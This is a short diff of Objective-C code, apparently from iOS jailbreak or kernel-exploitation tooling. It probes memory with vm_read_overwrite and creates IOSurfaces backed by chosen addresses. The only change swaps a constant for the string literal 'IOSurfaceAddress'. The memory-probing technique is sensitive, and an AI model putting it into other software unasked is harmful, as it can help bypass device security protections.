@@ -1973,12 +1973,12 @@ __attribute__((noinline)) static void KPMitigationTextAnchor(void) {}
                                             fpRd1 = vm_read_overwrite(mach_task_self(), fpRem + ps, 1, (vm_address_t)&fpB1, &gfp);
                                             fpRd2 = vm_read_overwrite(mach_task_self(), fpRem + ps * 2, 1, (vm_address_t)&fpB2, &gfp);
                                             IOSurfaceRef s1 = IOSurfaceCreate((__bridge CFDictionaryRef)@{
-                                                (__bridge NSString *)kIOSurfaceAddress: @((uint64_t)(fpRem + ps)),
+                                                @"IOSurfaceAddress": @((uint64_t)(fpRem + ps)),
                                                 (__bridge NSString *)kIOSurfaceAllocSize: @(ps)
                                             });
                                             if (s1) { fpSurf1 = 1; CFRelease(s1); }
                                             IOSurfaceRef s2 = IOSurfaceCreate((__bridge CFDictionaryRef)@{
-                                                (__bridge NSString *)kIOSurfaceAddress: @((uint64_t)(fpRem + ps * 2)),
+                                                @"IOSurfaceAddress": @((uint64_t)(fpRem + ps * 2)),
                                                 (__bridge NSString *)kIOSurfaceAllocSize: @(ps)
                                             });
                                             if (s2) { fpSurf2 = 1; CFRelease(s2); }
